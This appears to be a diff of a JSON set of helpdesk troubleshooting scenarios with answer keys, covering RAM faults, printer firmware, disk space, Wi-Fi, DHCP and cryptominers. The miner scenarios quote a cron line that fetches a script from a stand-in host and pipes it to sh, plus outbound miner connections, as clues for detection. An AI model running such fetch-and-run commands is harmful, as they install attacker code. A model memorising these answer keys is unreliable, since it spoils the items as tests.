@@ -2546,23 +2546,30 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0023",
-   "dx": "rogue_dhcp",
-   "from": "Several users, Floor 1",
-   "subj": "Some people on floor 1 have no network",
-   "body": "About half the people on floor 1 have no internet or drives. The other half are fine. Rebooting sometimes fixes it.",
+   "id": "hd-0262",
+   "dx": "faulty_ram",
+   "subj": "Photos and ZIP archives come out corrupted after copying",
+   "body": "Some RAW files I copy from the card to the editing PC show stripes or won't open. ZIPs I make for clients fail a test. No blue screens, the PC seems fine otherwise.",
    "c": {
-    "ipcfg": "Affected PC: IPv4 192.168.0.143, gateway 192.168.0.1, DHCP server 192.168.0.1, DNS 192.168.0.1.",
-    "change": "\"Marketing are running an event in the atrium, they brought their own Wi-Fi box.\"",
-    "svc": "DHCP01: scope healthy, 40% used. Switch: 192.168.0.1 seen on Gi1/0/40 (atrium), vendor 'TP-Link'.",
-    "ping": "Affected PC: 8.8.8.8 timeout. Gateway 192.168.0.1 replies."
+    "error": "7-Zip test of client archive: \"CRC Failed : IMG_4471.CR3\". Photoshop: \"Could not complete your request because the file appears to be from a camera model which is not supported...\" on files that opened the day before.",
+    "remote": "Copied the same 20 GB folder twice and compared hashes: 7 files differ between the two copies. On a colleague's PC both copies are identical. MemTest86 (USB boot), pass 1: 'Test 7 [Moving inversions, random pattern]' - 41 errors, all in the same address range.",
+    "res": "SSD SMART: no reallocated sectors, 0 CRC errors. NVMe health 98%.",
+    "chg": "Card reader replaced last month. No software changes.",
+    "others": "\"Same card works on the laptop.\""
    },
-   "why": "A consumer router plugged in on its LAN side is answering DHCP faster than the real server. Unplug it, then turn on DHCP snooping.",
    "key": [
-    "ipcfg",
-    "svc"
+    "remote"
    ],
-   "lesson": "Clients getting a strange range like 192.168.0.x from an unknown DHCP server: find the device on the switch and enable DHCP snooping."
+   "why": "A bad RAM module flips bits in data passing through memory, so copies and archives come out different each time. The disk is healthy; the memory test finds errors in one address range. Replace the faulty stick.",
+   "lesson": "Silent data corruption (different checksums on repeated copies) with a healthy disk points at RAM. Not every memory fault causes a blue screen.",
+   "topics": [
+    "Hardware",
+    "Data integrity"
+   ],
+   "near": {
+    "failed_disk": "SMART is clean, and the same file copied twice gives different results. What does every copy pass through?"
+   },
+   "from": "Mira, Photographer (Studio)"
   },
   {
    "id": "hd-0024",
@@ -3412,32 +3419,31 @@
    "from": "Jasmine, Marketing (new starter)"
   },
   {
-   "id": "hd-0048",
-   "dx": "firewall_rule",
-   "subj": "Reporting app can't find the new database",
-   "body": "We moved the reporting DB to the new server SQL03 yesterday. On SQL03 itself, Management Studio connects fine. From the app server we get 'server was not found or was not accessible'.",
+   "id": "hd-0070",
+   "dx": "printer_firmware",
+   "from": "Kofi, Planning",
+   "subj": "A3 printer dead after I printed a site plan",
+   "body": "I sent a site plan PDF to the big A3 printer on the 2nd floor and now its display shows an error with a long number and nobody can print. I'm scared I broke it.",
    "c": {
-    "error": "\"A network-related or instance-specific error occurred while establishing a connection to SQL Server. The server was not found or was not accessible... (provider: TCP Provider, error: 0)\"",
-    "remote": "From APP02: Test-NetConnection sql03 -Port 1433\nComputerName     : sql03\nRemoteAddress    : 10.20.1.15\nRemotePort       : 1433\nTcpTestSucceeded : False\n(PingSucceeded True)",
-    "logs": "SQL03 pfirewall.log:\n2026-12-03 09:14:22 DROP TCP 10.20.3.21 10.20.1.15 51544 1433 52 S 3125 0 64240 - - - RECEIVE",
-    "svc": "SQL03: MSSQLSERVER running, TCP/IP enabled, listening on 0.0.0.0:1433 (netstat).",
-    "dns": "sql03.corp.example -> 10.20.1.15. Correct."
+    "error": "Control panel: '49.4C02 ERROR  Turn off then on'.",
+    "svc": "Print server queue PRN-2F-A3: Kofi's job 'site-plan-rev7.pdf' at the top with status Error, 9 jobs waiting behind it.",
+    "chg": "No changes. Printer firmware dated 2019. The vendor's newer firmware release notes list 'fixes 49.4C02 errors on certain PDF and PostScript jobs'.",
+    "remote": "After turning it off and on, the printer comes up Ready and the queue drains, until Kofi's job reaches it again: 49.4C02 once more. Other PDFs print fine.",
+    "ping": "Printer replies to ping while the error is displayed."
    },
    "key": [
-    "remote",
-    "logs"
+    "error",
+    "chg",
+    "remote"
    ],
-   "why": "SQL Server is listening, but the Windows Defender Firewall on the new server has no inbound rule for TCP 1433, so connections from other machines are dropped. Local connections don't cross the host firewall. Add a rule scoped to the app servers.",
-   "lesson": "'Works locally, fails remotely' plus a listening service = something in the path is blocking. Test-NetConnection -Port and the firewall log (DROP) prove it quickly.",
+   "why": "A 49.xxxx error on these printers is the firmware crashing. The old firmware can't process something in this one PDF and hangs the whole printer for everyone. Delete the job, restart the printer and update the firmware; as a workaround, print that file as an image.",
+   "lesson": "HP '49' errors are firmware crashes, usually triggered by one specific job. Clear the job, restart, then update firmware instead of replacing hardware.",
    "topics": [
-    "Windows Server",
-    "SQL Server",
-    "Networking"
+    "Printing"
    ],
    "near": {
-    "service_crashed": "The service is running and listening. Something between the client and the port is dropping the SYNs."
-   },
-   "from": "Daniel, BI Developer"
+    "spooler": "The print server is fine and still accepting jobs; the printer itself is showing the error."
+   }
   },
   {
    "id": "ap-0028",
@@ -3518,26 +3524,25 @@
    "from": "Service Desk (team lead)"
   },
   {
-   "id": "ap-0029",
-   "dx": "monitor_input",
-   "from": "Nadia, Reception",
-   "subj": "Screen says 'No DP Cable' after the cleaners were in",
-   "body": "Came in this morning and my monitor just shows a little box saying 'No DP Cable' and then goes to sleep. The computer is definitely on, I can hear it. The night cleaners dust the desks.",
+   "id": "ap-0060",
+   "dx": "fuser",
+   "from": "Marketing coordinator",
+   "subj": "Toner flakes off our brochures, and now plain pages too",
+   "body": "Our brochure card stock started coming out with the toner flaking off. We blamed the card, but now even normal letters smear when you run a thumb over them. We tried the 'Heavy' paper setting already. No change.",
    "c": {
-    "visual": "The PC connects to the monitor with an HDMI cable in the HDMI 1 socket. The monitor's on-screen menu shows the active source as DisplayPort, with auto-detect turned off.",
-    "swap": "A known-good HDMI cable: same 'No DP Cable' message.",
-    "post": "Fans spin, Num Lock LED toggles, Windows startup sound plays.",
-    "others": "\"The other desks are fine.\""
+    "devmgr": "Print settings: paper type 'Heavy' for the card jobs and 'Plain' for letters, both matching the paper actually loaded.",
+    "visual": "Toner rubs off plain paper with a thumb. Pages come out barely warm. The supplies page shows fuser kit life remaining: 0%.",
+    "swap": "New toner cartridge: no change.",
+    "symptom": "\"It sits on 'Warming up' for ages in the morning now.\""
    },
    "key": [
     "visual",
-    "swap"
+    "devmgr"
    ],
-   "why": "The monitor's input was changed to DisplayPort, most likely when its buttons were pressed during cleaning. Auto-detect is off, so it never looks at HDMI 1 where the PC is connected.",
-   "lesson": "Read the monitor's message: 'No DP cable' or 'HDMI 2: no signal' tells you which input it is watching. Check the input selection before you swap cables or PCs.",
+   "why": "The fuser is worn out and no longer gets hot enough. Heavy card, which needs the most heat, failed first; now plain paper fails too. The media-type settings are correct.",
+   "lesson": "Toner not bonding: check that the media-type setting matches the loaded paper first (heavy stock needs more heat). If it fails on every media type, the fuser itself isn't fusing.",
    "topics": [
-    "Hardware",
-    "Display"
+    "Printers"
    ],
    "set": "aplus"
   },
@@ -3740,32 +3745,27 @@
    "from": "Ben, Customer Service"
   },
   {
-   "id": "hd-0055",
-   "dx": "disk_full",
-   "subj": "Laptop flagged as out of compliance again",
-   "body": "I keep getting emails saying my laptop is missing patches. It tries every night and fails. Now Excel won't save the budget workbook either. I restarted yesterday like you asked.",
+   "id": "ap-0038",
+   "dx": "wifi_interference",
+   "from": "Ines, remote recruiter",
+   "subj": "Video calls freeze every evening in my flat",
+   "body": "My Teams calls are fine in the morning but from about 6pm the video freezes and people say I sound robotic. My laptop is only a couple of metres from the box. Speed test this morning: 90 Mbps. Tonight: 3 Mbps.",
    "c": {
-    "error": "Windows Update: \"There were some problems installing updates... (0x80070070)\". Excel: \"Disk is full.\"",
-    "res": "C: 476 GB, 1.1 GB free. Largest folder: C:\\Users\\priya\\OneDrive - Example Corp (418 GB), every folder set to 'Always keep on this device'. CPU 9%, RAM 58%.",
-    "logs": "srv 2013: The C: disk is at or near capacity. You may need to delete some files.",
-    "change": "\"I clicked 'Always keep on this device' on the whole OneDrive so I could work on the plane last month.\"",
-    "when": "\"Restarted yesterday afternoon, still the same.\""
+    "ipconfig": "netsh wlan show interfaces: Band 2.4 GHz, Channel 6, Signal 92%. netsh wlan show networks mode=bssid: 27 networks in range, 19 on 2.4 GHz, eight of them on channel 6. Her own router also broadcasts a 5 GHz network the laptop isn't using.",
+    "others": "\"My flatmate's desktop is wired and never freezes.\"",
+    "change": "\"Nothing on my side. Loads of new neighbours moved into the building this year.\"",
+    "devmgr": "Intel Wi-Fi 6 AX201: working properly, current driver. Supports 5 GHz."
    },
    "key": [
-    "res",
-    "error"
+    "ipconfig",
+    "others"
    ],
-   "why": "Pinning the entire OneDrive library made every synced file download locally and filled C:. Windows Update error 0x80070070 is ERROR_DISK_FULL. Set the folders back to 'Free up space' (Files On-Demand) and the updates install.",
-   "lesson": "Update error 0x80070070 means 'not enough disk space'. With OneDrive Files On-Demand, 'Always keep on this device' turns cloud placeholders into real local files.",
+   "why": "The signal is strong, but the laptop sits on a crowded 2.4 GHz channel shared with many neighbouring networks that get busy in the evening. Airtime contention, not distance, kills the call.",
+   "lesson": "Good signal but poor performance = congestion or interference, not distance. Survey the channels (netsh wlan or a Wi-Fi analyzer app) and move to 5 GHz or a quieter channel.",
    "topics": [
-    "Windows",
-    "OneDrive",
-    "Windows Update"
+    "Networking"
    ],
-   "near": {
-    "pending_reboot": "They already rebooted and it still fails. Look at what the update error code means."
-   },
-   "from": "Priya, Finance"
+   "set": "aplus"
   },
   {
    "id": "ap-0032",
@@ -4218,27 +4218,32 @@
    "from": "Ivan, Linux Admin"
   },
   {
-   "id": "ap-0038",
-   "dx": "wifi_interference",
-   "from": "Ines, remote recruiter",
-   "subj": "Video calls freeze every evening in my flat",
-   "body": "My Teams calls are fine in the morning but from about 6pm the video freezes and people say I sound robotic. My laptop is only a couple of metres from the box. Speed test this morning: 90 Mbps. Tonight: 3 Mbps.",
+   "id": "hd-0055",
+   "dx": "disk_full",
+   "subj": "Laptop flagged as out of compliance again",
+   "body": "I keep getting emails saying my laptop is missing patches. It tries every night and fails. Now Excel won't save the budget workbook either. I restarted yesterday like you asked.",
    "c": {
-    "ipconfig": "netsh wlan show interfaces: Band 2.4 GHz, Channel 6, Signal 92%. netsh wlan show networks mode=bssid: 27 networks in range, 19 on 2.4 GHz, eight of them on channel 6. Her own router also broadcasts a 5 GHz network the laptop isn't using.",
-    "others": "\"My flatmate's desktop is wired and never freezes.\"",
-    "change": "\"Nothing on my side. Loads of new neighbours moved into the building this year.\"",
-    "devmgr": "Intel Wi-Fi 6 AX201: working properly, current driver. Supports 5 GHz."
+    "error": "Windows Update: \"There were some problems installing updates... (0x80070070)\". Excel: \"Disk is full.\"",
+    "res": "C: 476 GB, 1.1 GB free. Largest folder: C:\\Users\\priya\\OneDrive - Example Corp (418 GB), every folder set to 'Always keep on this device'. CPU 9%, RAM 58%.",
+    "logs": "srv 2013: The C: disk is at or near capacity. You may need to delete some files.",
+    "change": "\"I clicked 'Always keep on this device' on the whole OneDrive so I could work on the plane last month.\"",
+    "when": "\"Restarted yesterday afternoon, still the same.\""
    },
    "key": [
-    "ipconfig",
-    "others"
+    "res",
+    "error"
    ],
-   "why": "The signal is strong, but the laptop sits on a crowded 2.4 GHz channel shared with many neighbouring networks that get busy in the evening. Airtime contention, not distance, kills the call.",
-   "lesson": "Good signal but poor performance = congestion or interference, not distance. Survey the channels (netsh wlan or a Wi-Fi analyzer app) and move to 5 GHz or a quieter channel.",
+   "why": "Pinning the entire OneDrive library made every synced file download locally and filled C:. Windows Update error 0x80070070 is ERROR_DISK_FULL. Set the folders back to 'Free up space' (Files On-Demand) and the updates install.",
+   "lesson": "Update error 0x80070070 means 'not enough disk space'. With OneDrive Files On-Demand, 'Always keep on this device' turns cloud placeholders into real local files.",
    "topics": [
-    "Networking"
+    "Windows",
+    "OneDrive",
+    "Windows Update"
    ],
-   "set": "aplus"
+   "near": {
+    "pending_reboot": "They already rebooted and it still fails. Look at what the update error code means."
+   },
+   "from": "Priya, Finance"
   },
   {
    "id": "hd-0066",
@@ -4400,31 +4405,32 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0070",
-   "dx": "printer_firmware",
-   "from": "Kofi, Planning",
-   "subj": "A3 printer dead after I printed a site plan",
-   "body": "I sent a site plan PDF to the big A3 printer on the 2nd floor and now its display shows an error with a long number and nobody can print. I'm scared I broke it.",
+   "id": "hd-0048",
+   "dx": "firewall_rule",
+   "subj": "Reporting app can't find the new database",
+   "body": "We moved the reporting DB to the new server SQL03 yesterday. On SQL03 itself, Management Studio connects fine. From the app server we get 'server was not found or was not accessible'.",
    "c": {
-    "error": "Control panel: '49.4C02 ERROR  Turn off then on'.",
-    "svc": "Print server queue PRN-2F-A3: Kofi's job 'site-plan-rev7.pdf' at the top with status Error, 9 jobs waiting behind it.",
-    "chg": "No changes. Printer firmware dated 2019. The vendor's newer firmware release notes list 'fixes 49.4C02 errors on certain PDF and PostScript jobs'.",
-    "remote": "After turning it off and on, the printer comes up Ready and the queue drains, until Kofi's job reaches it again: 49.4C02 once more. Other PDFs print fine.",
-    "ping": "Printer replies to ping while the error is displayed."
+    "error": "\"A network-related or instance-specific error occurred while establishing a connection to SQL Server. The server was not found or was not accessible... (provider: TCP Provider, error: 0)\"",
+    "remote": "From APP02: Test-NetConnection sql03 -Port 1433\nComputerName     : sql03\nRemoteAddress    : 10.20.1.15\nRemotePort       : 1433\nTcpTestSucceeded : False\n(PingSucceeded True)",
+    "logs": "SQL03 pfirewall.log:\n2026-12-03 09:14:22 DROP TCP 10.20.3.21 10.20.1.15 51544 1433 52 S 3125 0 64240 - - - RECEIVE",
+    "svc": "SQL03: MSSQLSERVER running, TCP/IP enabled, listening on 0.0.0.0:1433 (netstat).",
+    "dns": "sql03.corp.example -> 10.20.1.15. Correct."
    },
    "key": [
-    "error",
-    "chg",
-    "remote"
+    "remote",
+    "logs"
    ],
-   "why": "A 49.xxxx error on these printers is the firmware crashing. The old firmware can't process something in this one PDF and hangs the whole printer for everyone. Delete the job, restart the printer and update the firmware; as a workaround, print that file as an image.",
-   "lesson": "HP '49' errors are firmware crashes, usually triggered by one specific job. Clear the job, restart, then update firmware instead of replacing hardware.",
+   "why": "SQL Server is listening, but the Windows Defender Firewall on the new server has no inbound rule for TCP 1433, so connections from other machines are dropped. Local connections don't cross the host firewall. Add a rule scoped to the app servers.",
+   "lesson": "'Works locally, fails remotely' plus a listening service = something in the path is blocking. Test-NetConnection -Port and the firewall log (DROP) prove it quickly.",
    "topics": [
-    "Printing"
+    "Windows Server",
+    "SQL Server",
+    "Networking"
    ],
    "near": {
-    "spooler": "The print server is fine and still accepting jobs; the printer itself is showing the error."
-   }
+    "service_crashed": "The service is running and listening. Something between the client and the port is dropping the SYNs."
+   },
+   "from": "Daniel, BI Developer"
   },
   {
    "id": "hd-0071",
@@ -4684,31 +4690,27 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0077",
-   "dx": "cryptominer",
-   "from": "Monitoring alert",
-   "subj": "WEB07 load average above 30 for 6 hours",
-   "body": "ALERT: WEB07 (4 vCPU) load average > 30 for 6h. Response times on the internal wiki are 5-10x normal. No deploys this week.",
+   "id": "ap-0051",
+   "dx": "sys_files",
+   "from": "Patch compliance report",
+   "subj": "ACC-PC14 fails the cumulative update every month",
+   "body": "Patch report shows ACC-PC14 has failed the monthly cumulative update four months running with 0x800f081f. The user says the PC is 'fine'. It reboots, gets to 100%, then says it's undoing changes.",
    "c": {
-    "res": "top:\nload average: 32.10, 31.87, 30.95\n  PID USER      %CPU COMMAND\n 4121 www-data 389.0 [kswapd0]\n 2210 www-data   3.1 php-fpm: pool www\nfree -m: 5 GB free, swap unused.",
-    "svc": "ls -l /proc/4121/exe -> /tmp/.ICE-unix/.k/kswapd0 (deleted)\nss -tnp: ESTAB 10.10.3.17:51834 -> 198.51.100.77:3333 users:((\"kswapd0\",pid=4121))",
-    "logs": "crontab -l -u www-data:\n*/10 * * * * curl -fsSL http://198.51.100.77/k.sh | sh\n(added 2 days ago; nobody on the team recognises it)",
-    "chg": "Nothing logged. The wiki's file-upload plugin is 3 years out of date."
+    "eventvwr": "System: WindowsUpdateClient Event 20, 'Installation Failure: Windows failed to install the following update with error 0x800F081F: 2026-11 Cumulative Update for Windows 11 Version 24H2 for x64-based Systems.'",
+    "safemode": "Elevated prompt: DISM /Online /Cleanup-Image /ScanHealth -> 'The component store is repairable.' DISM /Online /Cleanup-Image /RestoreHealth -> 'The restore operation completed successfully.' The update then installs.",
+    "bios": "Drive SMART status: OK. 112 GB free on C:.",
+    "ipconfig": "Reaches the update server normally; Defender definition updates install every day."
    },
    "key": [
-    "res",
-    "svc",
-    "logs"
+    "eventvwr",
+    "safemode"
    ],
-   "why": "A cryptominer is running as the web server user, named like the kernel's kswapd0 thread, but real kernel threads run as root and have no executable in /tmp. It connects to a mining pool port and a cron entry re-downloads it. Isolate the server, find the way in (probably the outdated upload plugin) and rebuild rather than clean.",
-   "lesson": "A 'kernel thread' owned by a normal user, running from /tmp, with an outbound connection is malware in disguise. Check /proc/<pid>/exe and the user's crontab, and rebuild compromised servers.",
+   "why": "The Windows component store is damaged, so the update can't find the source files it needs (0x800F081F) and rolls back. DISM repaired the store, after which the update installs.",
+   "lesson": "Updates that keep failing with source or missing-file errors point to component store damage: run DISM /RestoreHealth, then sfc /scannow, then retry the update.",
    "topics": [
-    "Security",
-    "Linux"
+    "Operating Systems"
    ],
-   "near": {
-    "hdc_runaway_process": "A buggy process doesn't rename itself after a kernel thread, run from /tmp, and call out to port 3333."
-   }
+   "set": "aplus"
   },
   {
    "id": "hd-0078",
@@ -5186,27 +5188,31 @@
    }
   },
   {
-   "id": "ap-0051",
-   "dx": "sys_files",
-   "from": "Patch compliance report",
-   "subj": "ACC-PC14 fails the cumulative update every month",
-   "body": "Patch report shows ACC-PC14 has failed the monthly cumulative update four months running with 0x800f081f. The user says the PC is 'fine'. It reboots, gets to 100%, then says it's undoing changes.",
+   "id": "hd-0077",
+   "dx": "cryptominer",
+   "from": "Monitoring alert",
+   "subj": "WEB07 load average above 30 for 6 hours",
+   "body": "ALERT: WEB07 (4 vCPU) load average > 30 for 6h. Response times on the internal wiki are 5-10x normal. No deploys this week.",
    "c": {
-    "eventvwr": "System: WindowsUpdateClient Event 20, 'Installation Failure: Windows failed to install the following update with error 0x800F081F: 2026-11 Cumulative Update for Windows 11 Version 24H2 for x64-based Systems.'",
-    "safemode": "Elevated prompt: DISM /Online /Cleanup-Image /ScanHealth -> 'The component store is repairable.' DISM /Online /Cleanup-Image /RestoreHealth -> 'The restore operation completed successfully.' The update then installs.",
-    "bios": "Drive SMART status: OK. 112 GB free on C:.",
-    "ipconfig": "Reaches the update server normally; Defender definition updates install every day."
+    "res": "top:\nload average: 32.10, 31.87, 30.95\n  PID USER      %CPU COMMAND\n 4121 www-data 389.0 [kswapd0]\n 2210 www-data   3.1 php-fpm: pool www\nfree -m: 5 GB free, swap unused.",
+    "svc": "ls -l /proc/4121/exe -> /tmp/.ICE-unix/.k/kswapd0 (deleted)\nss -tnp: ESTAB 10.10.3.17:51834 -> 198.51.100.77:3333 users:((\"kswapd0\",pid=4121))",
+    "logs": "crontab -l -u www-data:\n*/10 * * * * curl -fsSL http://198.51.100.77/k.sh | sh\n(added 2 days ago; nobody on the team recognises it)",
+    "chg": "Nothing logged. The wiki's file-upload plugin is 3 years out of date."
    },
    "key": [
-    "eventvwr",
-    "safemode"
+    "res",
+    "svc",
+    "logs"
    ],
-   "why": "The Windows component store is damaged, so the update can't find the source files it needs (0x800F081F) and rolls back. DISM repaired the store, after which the update installs.",
-   "lesson": "Updates that keep failing with source or missing-file errors point to component store damage: run DISM /RestoreHealth, then sfc /scannow, then retry the update.",
+   "why": "A cryptominer is running as the web server user, named like the kernel's kswapd0 thread, but real kernel threads run as root and have no executable in /tmp. It connects to a mining pool port and a cron entry re-downloads it. Isolate the server, find the way in (probably the outdated upload plugin) and rebuild rather than clean.",
+   "lesson": "A 'kernel thread' owned by a normal user, running from /tmp, with an outbound connection is malware in disguise. Check /proc/<pid>/exe and the user's crontab, and rebuild compromised servers.",
    "topics": [
-    "Operating Systems"
+    "Security",
+    "Linux"
    ],
-   "set": "aplus"
+   "near": {
+    "hdc_runaway_process": "A buggy process doesn't rename itself after a kernel thread, run from /tmp, and call out to port 3333."
+   }
   },
   {
    "id": "hd-0089",
@@ -5813,52 +5819,52 @@
    }
   },
   {
-   "id": "hd-0104",
-   "dx": "pw_expired",
-   "from": "Backup report (automated)",
-   "subj": "Backup summary: 0 of 14 succeeded",
-   "body": "Nightly backup summary for 05/12/2026: 14 failed, 0 succeeded. Error on all: 'Unable to connect to the backup agent service'. Previous night: 14 succeeded.",
+   "id": "hd-0150",
+   "dx": "dhcp_exhausted",
+   "from": "Events team",
+   "subj": "Half the visitors at partner day can't get online",
+   "body": "We have about 300 partners in the atrium for our annual partner day. The first lot got online fine, but since the coffee break nobody new can, and some who stepped out can't get back on.",
    "c": {
-    "svc": "BKP01: service 'Backup Agent Service' is Stopped. Log On As: CORP\\svc-backup. Manual start → Error 1069: The service did not start due to a logon failure.",
-    "logs": "BKP01 System log, Event 7000: The Backup Agent Service service failed to start due to the following error: The service did not start due to a logon failure.\nBKP01 Security log, Event 4625: Logon Type 5, Account Name svc-backup, Status 0xC000006E, Sub Status 0xC0000071.",
-    "ad": "Get-ADUser svc-backup -Properties PasswordLastSet,PasswordNeverExpires,PasswordExpired\nPasswordLastSet      : 05/09/2026 02:10:51\nPasswordNeverExpires : False\nPasswordExpired      : True",
-    "res": "BKP01 C: 38% used; backup target NAS 52% free.",
-    "chg": "No changes logged against BKP01 or the backup software."
+    "svc": "DHCP01 → scope 172.20.60.0/24 'EVENT': 253 addresses, 253 in use (100%), lease 24 hours. Leases are 2-3 per attendee (laptop, phone, tablet).",
+    "logs": "DHCP01 Event 1063: There are no IP addresses available for lease in the scope or superscope \"172.20.60.0\".",
+    "ipcfg": "Visitor's phone: connected to PARTNER-DAY, 'No internet', IP 169.254.212.9.",
+    "chg": "Event network set up from last year's template (120 attendees)."
    },
    "key": [
-    "logs",
-    "ad"
+    "svc",
+    "logs"
    ],
-   "why": "The backup service runs as a normal domain account that follows the 90-day password policy. Its password expired, so the service can't log on (Error 1069, sub status 0xC0000071) and every backup fails. Set a new password and update the service; better, move it to a group managed service account.",
-   "lesson": "Event 7000 or Error 1069 'logon failure' on a service: check the service account's password status first. Service accounts should be gMSAs or have managed rotation, not the user expiry policy.",
+   "why": "The event scope was sized from last year's template for 120 people. With 300 attendees carrying two or three devices each, all 253 addresses were leased by the coffee break, and with a 24-hour lease none come back. Widen the scope (a /22) and shorten the lease to an hour for event networks.",
+   "lesson": "Size DHCP scopes for devices, not people: assume two or three per person, and use short leases on visitor networks.",
    "topics": [
-    "Active Directory",
-    "Service accounts"
+    "DHCP",
+    "Events"
    ],
    "near": {
-    "service_crashed": "The service didn't crash: it can't log on. Why not?"
+    "wifi_guest": "They're on the right network. It has no addresses left to give them."
    }
   },
   {
-   "id": "ap-0060",
-   "dx": "fuser",
-   "from": "Marketing coordinator",
-   "subj": "Toner flakes off our brochures, and now plain pages too",
-   "body": "Our brochure card stock started coming out with the toner flaking off. We blamed the card, but now even normal letters smear when you run a thumb over them. We tried the 'Heavy' paper setting already. No change.",
+   "id": "ap-0029",
+   "dx": "monitor_input",
+   "from": "Nadia, Reception",
+   "subj": "Screen says 'No DP Cable' after the cleaners were in",
+   "body": "Came in this morning and my monitor just shows a little box saying 'No DP Cable' and then goes to sleep. The computer is definitely on, I can hear it. The night cleaners dust the desks.",
    "c": {
-    "devmgr": "Print settings: paper type 'Heavy' for the card jobs and 'Plain' for letters, both matching the paper actually loaded.",
-    "visual": "Toner rubs off plain paper with a thumb. Pages come out barely warm. The supplies page shows fuser kit life remaining: 0%.",
-    "swap": "New toner cartridge: no change.",
-    "symptom": "\"It sits on 'Warming up' for ages in the morning now.\""
+    "visual": "The PC connects to the monitor with an HDMI cable in the HDMI 1 socket. The monitor's on-screen menu shows the active source as DisplayPort, with auto-detect turned off.",
+    "swap": "A known-good HDMI cable: same 'No DP Cable' message.",
+    "post": "Fans spin, Num Lock LED toggles, Windows startup sound plays.",
+    "others": "\"The other desks are fine.\""
    },
    "key": [
     "visual",
-    "devmgr"
+    "swap"
    ],
-   "why": "The fuser is worn out and no longer gets hot enough. Heavy card, which needs the most heat, failed first; now plain paper fails too. The media-type settings are correct.",
-   "lesson": "Toner not bonding: check that the media-type setting matches the loaded paper first (heavy stock needs more heat). If it fails on every media type, the fuser itself isn't fusing.",
+   "why": "The monitor's input was changed to DisplayPort, most likely when its buttons were pressed during cleaning. Auto-detect is off, so it never looks at HDMI 1 where the PC is connected.",
+   "lesson": "Read the monitor's message: 'No DP cable' or 'HDMI 2: no signal' tells you which input it is watching. Check the input selection before you swap cables or PCs.",
    "topics": [
-    "Printers"
+    "Hardware",
+    "Display"
    ],
    "set": "aplus"
   },
@@ -6048,27 +6054,30 @@
    }
   },
   {
-   "id": "ap-0063",
-   "dx": "wifi_interference",
-   "from": "Callum, freelance accountant",
-   "subj": "Garden office laptop crawls, house is fine",
-   "body": "I moved my desk into the new garden office at the bottom of the garden. Out there web pages take forever and uploads to my clients' portals time out. Back in the kitchen everything is quick.",
+   "id": "hd-0171",
+   "dx": "cryptominer",
+   "from": "Building manager",
+   "subj": "Workstation in design studio roaring all night",
+   "body": "Security say one of the big computers in the design studio is howling every night with the fans at full blast, and the room is warm in the morning. In the daytime it's quiet. It's Ezra's, and he leaves at 5.",
    "c": {
-    "ipconfig": "In the garden office: Signal 30%, Rssi -79, Band 2.4 GHz, Receive rate 26 Mbps. In the kitchen: Signal 95%, Band 5 GHz, Receive rate 866.7 Mbps.",
-    "visual": "The garden office is about 25 m from the house and has a metal-clad wall facing it. The only router is in the hallway at the front of the house.",
-    "taskmgr": "No unusual CPU, memory or disk load.",
-    "change": "\"Same laptop as always. I just moved desks.\""
+    "res": "Remote check at 23:40: GPU 99% utilisation, 81 C. CPU 12%. Busy process: 'nvcontainer-helper.exe' in C:\\Users\\Public\\Libraries\\ (not a driver location). At 11:00 the next day the process isn't running.",
+    "logs": "Task Scheduler: task 'GPU Driver Telemetry' starts the helper at 19:00 and kills it at 07:00, created 14 Nov under ezra.k. Firewall log: outbound TCP 4444 to 198.51.100.200 from that process all night.",
+    "change": "\"Mid-November I installed a free 'render accelerator' plug-in I found on a forum.\"",
+    "svc": "Render farm queue: no jobs submitted from Ezra's workstation outside office hours."
    },
    "key": [
-    "ipconfig",
-    "visual"
+    "res",
+    "logs"
    ],
-   "why": "Distance and the metal cladding leave the garden office with a very weak signal, so the laptop drops to 2.4 GHz at a low data rate with retries.",
-   "lesson": "Speed that depends on where you sit = signal strength. Fix coverage (mesh node, outdoor point-to-point link, or a cable to an access point in the outbuilding) rather than the laptop.",
+   "why": "The 'render accelerator' installed a GPU miner that a scheduled task runs only at night, when nobody notices the noise. It sits outside any driver folder and talks to an external pool all night, and there are no legitimate render jobs. Isolate the machine, remove it, reset credentials and block the plug-in source.",
+   "lesson": "A GPU working hard when nobody is and no jobs are queued: find the process, its path and how it starts. Miners hide in schedules and fake driver names.",
    "topics": [
-    "Networking"
+    "Security",
+    "Windows"
    ],
-   "set": "aplus"
+   "near": {
+    "hdc_av_scan": "An antivirus scan doesn't use the GPU, live in a public folder or talk to port 4444 all night."
+   }
   },
   {
    "id": "hd-0110",
@@ -6378,27 +6387,31 @@
    }
   },
   {
-   "id": "ap-0068",
-   "dx": "monitor_input",
-   "from": "Abigail, Accounts",
-   "subj": "Pressed 'All Reset' on my monitor, now it just says HDMI 1",
-   "body": "I was adjusting the brightness in my monitor's menu, got lost and pressed 'All Reset'. Since then it just shows 'HDMI 1' in the corner and then 'No signal'. The PC is still running, I can hear Teams.",
+   "id": "hd-0125",
+   "dx": "license",
+   "from": "Felix, Operations (moved from Legal)",
+   "subj": "Acrobat only lets me read PDFs now",
+   "body": "Since I moved from Legal to Operations, Acrobat opens PDFs but Edit, Combine Files and Redact all show a little lock or ask me to buy something. Last week I could do all of that.",
    "c": {
-    "visual": "The PC is connected to the monitor's DisplayPort socket. After the reset, the menu shows input HDMI 1 and 'Auto source: Off', the factory default for this model.",
-    "swap": "Known-good DisplayPort cable: still 'HDMI 1 / No signal'.",
-    "devmgr": "Display settings, checked over a Quick Assist session: one external monitor detected, 2560x1440, active.",
-    "post": "PC fans running, Teams notification sounds audible."
+    "chg": "HR change 01/12: Felix moved from Legal to Operations. AD group membership updated automatically: removed from 'SG-Legal', added to 'SG-Operations'.",
+    "ad": "Adobe Admin Console → Users → Felix: product profiles: none. The 'Acrobat Pro - Legal' profile is synced from the AD group 'SG-Legal'. Operations has no Acrobat Pro profile.",
+    "error": "In Acrobat: Help → About shows 'Acrobat Reader'. Edit PDF: 'Upgrade to edit text and images in PDFs.'",
+    "others": "Colleagues still in Legal use all the Pro tools normally.",
+    "remote": "Signing out and back in to Acrobat with his work account: same result."
    },
    "key": [
-    "visual"
+    "chg",
+    "ad"
    ],
-   "why": "The factory reset put the monitor back on its default input (HDMI 1) with automatic source detection off, so it ignores the DisplayPort connection the PC uses.",
-   "lesson": "A monitor factory reset returns the input to the default (often HDMI 1) and may turn off auto-detect. After a reset, select the input the PC actually uses.",
